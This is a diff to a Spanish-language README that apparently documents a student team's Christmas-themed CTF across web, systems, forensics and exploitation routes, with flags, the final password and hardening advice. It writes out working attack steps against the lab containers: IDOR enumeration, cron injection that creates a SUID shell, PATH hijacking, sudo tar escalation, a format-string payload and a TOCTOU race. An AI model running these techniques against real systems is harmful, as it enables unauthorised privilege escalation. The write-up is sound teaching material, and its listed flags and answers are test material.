@@ -32,12 +32,12 @@ Este README resume las cuatro rutas, las capturas originales de cada integrante,
 
 ## 🎯 Resumen ejecutivo y requisitos
 
-El equipo completó las **4 rutas** del CTF y la puerta final: **19 flags de ruta** (la flag DNS de Bailarín y Rodolfo es compartida) más la **flag final**, los **4 fragmentos** y la contraseña que descifra la Lista de Regalos.
+El equipo completó las **4 rutas** del CTF y la puerta final: **20 flags de ruta** (la flag DNS de Bailarín y Rodolfo es compartida) más la **flag final**, los **4 fragmentos** y la contraseña que descifra la Lista de Regalos.
 
 | Resultado         | Valor                                                                                                                                 |
 | ----------------- | ------------------------------------------------------------------------------------------------------------------------------------- |
 | Rutas completadas | 4 de 4: Cometa (web), Trueno (sistemas), Bailarín (forense) y Rodolfo (élite)                                                         |
-| Flags de ruta     | 19 únicas; 20 entradas en el listado por niveles porque `GRINCH{3xf1ltr4c10n_p0r_dns}` es compartida por Bailarín (B4) y Rodolfo (R2) |
+| Flags de ruta     | 20 únicas; 21 entradas en el listado por niveles porque `GRINCH{3xf1ltr4c10n_p0r_dns}` es compartida por Bailarín (B4) y Rodolfo (R3) |
 | Fragmentos        | `3f7a2c` (Cometa) · `9b1e04` (Trueno) · `c2d8f1` (Bailarín) · `e07a93` (Rodolfo)                                                      |
 | Contraseña final  | `3f7a2c9b1e04c2d8f1e07a93` (concatenación en orden Cometa + Trueno + Bailarín + Rodolfo)                                              |
 | Flag final        | `GRINCH{l0s_4_r3n0s_s4lv4r0n_l4_n4v1d4d}`                                                                                             |
@@ -74,7 +74,7 @@ El briefing original del profesor está incluido en el repositorio: **[`BRIEFING
 | RUTA_WEB      | Cometa   | Juan Carlos |             5 | `3f7a2c`  |
 | RUTA_SISTEMAS | Trueno   | Arian       |             5 | `9b1e04`  |
 | RUTA_FORENSE  | Bailarín | Nieves      |       5 + ZIP | `c2d8f1`  |
-| RUTA_ELITE    | Rodolfo  | Adrián      | 4 + fragmento | `e07a93`  |
+| RUTA_ELITE    | Rodolfo  | Adrián      |             5 | `e07a93`  |
 
 La contraseña de la Lista de Regalos es la concatenación ordenada:
 
@@ -116,17 +116,18 @@ BAILARÍN
   FRAGMENTO 3: c2d8f1
 
 RODOLFO
-  R1  GRINCH{f0rm4t_str1ng_3n_3l_buz0n}
-  R2  GRINCH{3xf1ltr4c10n_p0r_dns}
-  R3  GRINCH{p1v0t1ng_4l_t4ll3r_1nt3rn0}
-  R4  GRINCH{r4c3_c0nd1t10n_t0ct0u_g4n4d4}
+  R1  GRINCH{r3v3rs1ng_d3l_tr1n30}
+  R2  GRINCH{f0rm4t_str1ng_3n_3l_buz0n}
+  R3  GRINCH{3xf1ltr4c10n_p0r_dns}
+  R4  GRINCH{p1v0t1ng_4l_t4ll3r_1nt3rn0}
+  R5  GRINCH{r4c3_c0nd1t10n_t0ct0u_g4n4d4}
   FRAGMENTO 4: e07a93
 
 FINAL
   GRINCH{l0s_4_r3n0s_s4lv4r0n_l4_n4v1d4d}
 ```
 
-Las contraseñas de laboratorio y las del ZIP/HTTP se han sustituido por marcadores. Las flags son el resultado del reto. La flag DNS `GRINCH{3xf1ltr4c10n_p0r_dns}` es compartida por Bailarín (B4) y Rodolfo (R2).
+Las contraseñas de laboratorio y las del ZIP/HTTP se han sustituido por marcadores. Las flags son el resultado del reto. La flag DNS `GRINCH{3xf1ltr4c10n_p0r_dns}` es compartida por Bailarín (B4) y Rodolfo (R3).
 
 ![Montaje final de los cuatro fragmentos y descifrado de la Lista de Regalos](capturas/final-lista-regalos.png)
 
@@ -171,7 +172,7 @@ flowchart TB
 ```
 
 - **Puertos publicados en el host:** `8080 → web-regalos:80`, `2222 → santa-srv:22` y `2223 → trineo-srv:22`.
-- **Red interna:** `taller-srv` solo es alcanzable desde `trineo-srv`; el acceso se hace con `ssh -L 8080:taller-srv:8080 rodolfo@trineo-srv`.
+- **Red interna:** `taller-srv` solo es alcanzable desde `trineo-srv`; el acceso se hace con `ssh -fN -L 9080:taller-srv:8080 rodolfo@trineo-srv` y `curl http://localhost:9080/`.
 - **Evidencias:** la ruta Bailarín copia `/opt/evidencias` y `/var/log/auth.log` desde `grinch-santa` con `docker cp` y trabaja sobre copias verificadas con SHA-256.
 
 <a id="capturas"></a>
@@ -223,6 +224,11 @@ curl -s http://localhost:8080/backup-elfos/config.php.bak
 curl -s -c /tmp/cometa.cookies \
   -d "usuario=elfo&clave=<CLAVE_ELFO>" \
   http://localhost:8080/login.php
+for i in $(seq 1 200); do
+  curl -s -b /tmp/cometa.cookies \
+    "http://localhost:8080/cartas.php?id=$i" | grep -q "no existe" \
+    || echo "ID $i existe"
+done
 curl -s -b /tmp/cometa.cookies "http://localhost:8080/cartas.php?id=77"
 
 # 3. LFI / path traversal en la plantilla de tarjetas
@@ -262,9 +268,18 @@ ls -l /opt/mantenimiento/limpieza.sh
 cat /etc/cron.d/mantenimiento
 echo 'cp /bin/bash /tmp/bash_duende; chmod 4755 /tmp/bash_duende' \
   >> /opt/mantenimiento/limpieza.sh
-
-# 3. Grupo almacén e inventario
+sleep 65
+ls -la /tmp/bash_duende
+/tmp/bash_duende -p
 id
+cat /home/duende/apuntes.txt
+
+# 3. Sesión completa como duende (con grupo almacén) e inventario
+mkdir -p /home/duende/.ssh
+chmod 700 /home/duende/.ssh
+echo "<clave publica>" > /home/duende/.ssh/authorized_keys
+chmod 600 /home/duende/.ssh/authorized_keys
+ssh -i /root/.ssh/id_duende duende@santa-srv
 cat /srv/almacen/.flag
 /usr/local/bin/inventario
 
@@ -279,6 +294,9 @@ cat /home/jefe-elfo/.flag > /tmp/jefe_flag
 EOF
 chmod +x /tmp/evil/tar
 PATH=/tmp/evil:$PATH /usr/local/bin/inventario
+/tmp/bash_jefe -p
+id
+cat /home/jefe-elfo/.flag
 
 # 5. sudo tar (GTFOBins): de jefe-elfo a root
 sudo -n tar -cf /dev/null /dev/null \
@@ -299,8 +317,14 @@ docker cp grinch-santa:/opt/evidencias/. ~/forense/evidencias/
 docker cp grinch-santa:/var/log/auth.log ~/forense/evidencias/
 sha256sum ~/forense/evidencias/*
 
-# auth.log: acceso SSH, sudo y creación de usuarios
+# auth.log y access.log: acceso SSH, sudo, reconocimiento y explotación web
 grep -E 'sshd|sudo' ~/forense/evidencias/auth.log
+grep '10.13.37.66' ~/forense/evidencias/access.log
+grep -o 'GRINCH{[^}]*}' ~/forense/evidencias/access.log | sort -u
+
+# Persistencia: cron oculto y clave SSH sospechosa
+cat ~/forense/evidencias/cron_trampa
+cat ~/forense/evidencias/authorized_keys_sospechoso
 
 # PCAP: consultas DNS de exfiltración y credenciales HTTP en claro
 tshark -r ~/forense/evidencias/capture_dns.pcap -T fields -e dns.qry.name
@@ -333,32 +357,54 @@ El ZIP `fragmento_bailarin.zip` usa ZipCrypto y su contraseña se deriva de la l
 <summary>🔴 Rodolfo — Adrián (Élite)</summary>
 
 ```bash
-# 1. Reversing de /opt/trineo: clave de 18 caracteres (XOR + longitud)
-python3 - <<'PY'
-t1 = [0x13, 0x37, 0x25, 0x12, 0x24]
-t2 = [0x41, 0x49, 0x4f, 0x37, 0x64, 0x86, 0x89, 0x39, 0x94, 0x4f,
-      0xa7, 0x53, 0xb3, 0x9a, 0xd8, 0x8c, 0xcd, 0x88]
-clave = bytes((((t2[i] - 7 * i) & 0xff) ^ t1[i % 5]) for i in range(18))
-# La clave resultante es la contraseña SSH de rodolfo; no se imprime aquí.
-PY
+# 1. Reconocimiento: trineo-srv resuelve, taller-srv no
+getent hosts trineo-srv
+getent hosts taller-srv
+ls -l /opt/
+strings /opt/trineo | grep clave_maestra
+echo SantaClaus2026 | /opt/trineo   # señuelo: no arranca el trineo
 
-# 2. Acceso a trineo-srv y format string en buzon-grinch (SUID de grinch)
+# 2. Reversing de /opt/trineo: clave XOR de 5 bytes y 18 caracteres
+objdump -d -M intel --no-show-raw-insn /opt/trineo | grep -E '2010|2020|xor|cmp'
+python3 - <<'PY'
+d = open('/opt/trineo', 'rb').read()
+k = d[0x2010:0x2015]
+e = d[0x2020:0x2032]
+clave = bytes((((e[i] - 7 * i) & 0xff) ^ k[i % 5]) for i in range(18))
+print(clave.decode())
+PY
+echo '<CLAVE_RODOLFO>' | /opt/trineo
 ssh rodolfo@trineo-srv
+
+# 3. Format string en buzon-grinch (SUID de grinch)
+id
+ls -l /usr/local/bin/buzon-grinch
+echo 'AAAABBBB.%p.%p.%p.%p.%p.%p.%p' | /usr/local/bin/buzon-grinch
 python3 - <<'PY'
 import struct
-payload = b"%1765c%8$n" + b"A" * 6 + struct.pack("<Q", 0x40409c) + b"\n"
-# El payload se envía a /usr/local/bin/buzon-grinch para escribir nivel_confianza,
-# abrir una shell como grinch y leer su diario.
+payload = b"%1$1765c%8$n" + b"AAAA" + struct.pack("<Q", 0x40409c)
+# Se envía a /usr/local/bin/buzon-grinch: nivel_confianza = 1765 y shell como grinch.
 PY
+cp /home/grinch/capture_dns.pcap /tmp/ && chmod 644 /tmp/capture_dns.pcap
+# Desde grinch-atacante:
+scp rodolfo@trineo-srv:/tmp/capture_dns.pcap .
 
-# 3. Pivoting al taller interno mediante túnel SSH
-ssh -L 8080:taller-srv:8080 rodolfo@trineo-srv
-curl http://127.0.0.1:8080/
+# 4. Exfiltración DNS en capture_dns.pcap
+tshark -r capture_dns.pcap -Y 'dns.flags.response==0' \
+  -T fields -e dns.qry.name | grep tunel
+# Se concatenan las seis etiquetas base32 y se decodifican como en Bailarín.
 
-# 4. TOCTOU en revisar-juguete (SUID root)
-ssh mecanico@taller-srv
-cd /home/mecanico/race
-python3 race_juguete_probe.py
+# 5. Pivoting al taller interno mediante túnel SSH
+ssh -fN -o StrictHostKeyChecking=no -L 9080:taller-srv:8080 rodolfo@trineo-srv
+curl -s http://localhost:9080/
+
+# 6. TOCTOU en revisar-juguete (SUID root)
+docker history grinch-taller:ctf --no-trunc --format '{{.CreatedBy}}' | grep chpasswd
+ssh -J rodolfo@trineo-srv mecanico@taller-srv
+ls -l /usr/local/bin/revisar-juguete
+# /tmp/race.c intercambia la ruta con renameat2(RENAME_EXCHANGE) mientras revisar-juguete
+# comprueba con lstat()/access(), duerme con usleep() y abre como root:
+gcc -O2 -o /tmp/race /tmp/race.c && /tmp/race
 ```
 
 **Fragmento 4 de 4:** `e07a93`.
@@ -413,7 +459,7 @@ python3 race_juguete_probe.py
         └── final_cmd.txt
 ```
 
-El archivo `.gitignore` aplica una política de lista blanca: solo versiona lo que aparece en este árbol. Los materiales de trabajo internos y los entregables académicos quedan fuera del repositorio.
+El archivo `.gitignore` aplica una política de lista blanca: solo versiona lo que aparece en este árbol. Los materiales de trabajo internos y los entregables académicos quedan fuera del repositorio; el informe final en Word (54 páginas y 41 figuras) se entrega aparte.
 
 <a id="reproduccion"></a>
 
@@ -445,7 +491,8 @@ openssl enc -d -aes-256-cbc -pbkdf2 \
 - **Entorno docente y estático.** El laboratorio está diseñado para ser reproducible; las imágenes, los logs y los PCAP están preparados para el ejercicio. La flag final solo es válida dentro de este entorno.
 - **Sin imagen de disco ni de memoria.** El análisis forense se apoya en siete artefactos de texto, PCAP y ZIP; no hay volcado de disco ni de RAM.
 - **Fechas no coincidentes.** `auth.log` se regenera al arrancar el contenedor y las fechas de los PCAP no coinciden con las de los logs. La línea temporal se normaliza por hora y no construye una fecha absoluta única.
-- **Capturas.** Algunas capturas de los compañeros son recortes de terminal de baja resolución. Las capturas web de Cometa se recortaron para eliminar pestañas y marcadores personales; la ruta Bailarín se capturó en WSL Ubuntu con zsh personalizado.
+- **Capturas.** Algunas capturas de los compañeros son recortes de terminal de baja resolución; la ruta Bailarín se capturó en WSL Ubuntu con zsh personalizado. Las capturas se conservan tal como las aportó su autor, con las credenciales redactadas. La memoria original de Trueno no contiene capturas literales de algunas salidas (`cat` de `/etc/cron.d/mantenimiento`, `apuntes.txt` y `/srv/almacen/.flag`): el informe final lo hace constar y recoge los comandos y resultados en las tablas y anexos.
+- **Código de la carrera TOCTOU.** El `/tmp/race.c` incluido en el informe es una versión limpia equivalente, no el fichero original de la sesión; reproduce el intercambio de ruta con `renameat2(RENAME_EXCHANGE)` y el bucle de intentos.
 - **Credenciales redactadas.** Las contraseñas de laboratorio, del ZIP y del flujo HTTP se muestran como marcadores (`<...>`); las flags se conservan porque son el resultado del reto.
 - **Un titular por ruta.** Cada ruta conserva la terminal o el navegador de su titular; no se han recreado rutas de compañeros en terminales ajenas.
 - **Imágenes fuera del repositorio.** Las imágenes Docker (~700 MB) se obtienen del profesor y no se versionan; el repositorio solo contiene documentación, capturas y el script de capturas.
@@ -459,7 +506,7 @@ La seguridad del reto no es una lista de fallos aislados: es una cadena. Cometa 
 - **Cometa (web):** retirar los backups del webroot, desactivar el listado (`Options -Indexes`), no guardar secretos en el código, comprobar la propiedad de cada recurso (no confiar en el `id` del cliente), validar las plantillas con lista blanca y `realpath()`, usar consultas preparadas, aplicar una lista blanca de extensiones y almacenar las subidas fuera del webroot con la ejecución deshabilitada. Los binarios setuid deben ser la excepción, no la norma.
 - **Trueno (sistemas):** eliminar la autenticación por contraseña en SSH, exigir claves o MFA, limitar intentos con `fail2ban`, usar contraseñas únicas y de alta entropía, permisos `750`/`700` en cron, auditoría de `/etc/cron.d` y de los scripts que ejecuta, rutas absolutas en binarios SUID, `PATH` seguro, reducción de SUID y `sudoers` restringido sin binarios que permitan ejecución arbitraria.
 - **Bailarín (forense):** `fail2ban` y alertas de autenticación, auditoría de `authorized_keys` y cron, filtrado de egreso y DNS, TLS/HSTS, prohibición de credenciales en formularios HTTP, cifrado fuerte (AES-256/7z) y gestión de secretos. La monitorización y la correlación con NTP convierten los logs aislados en una línea temporal defendible.
-- **Rodolfo (élite):** `printf("%s", entrada)`, compilación con `-Wformat -Wformat-security`, retirada de SUID innecesarios, no hornear secretos en imágenes de contenedor, segmentación real entre redes, no permitir SSH de pivote desde cualquier origen y `open` + `fstat`/`O_NOFOLLOW` en lugar de `access()` para evitar TOCTOU.
+- **Rodolfo (élite):** `printf("%s", entrada)`, compilación con `-Wformat -Wformat-security`, `PIE/ASLR` y `FORTIFY`, retirada de SUID innecesarios, secretos fuera del binario y de las imágenes de contenedor, segmentación real entre redes, no permitir SSH de pivote desde cualquier origen y, frente al TOCTOU, `open` + `fstat`/`O_NOFOLLOW` en lugar de `access()`.
 
 La lección transversal es que ningún control aislado es suficiente: la combinación de contraseñas fuertes, mínimo privilegio, permisos correctos, validación de entrada, segmentación, TLS y monitorización habría obligado al Grinch a dejar más rastro y habría reducido su ventana de oportunidad.
 
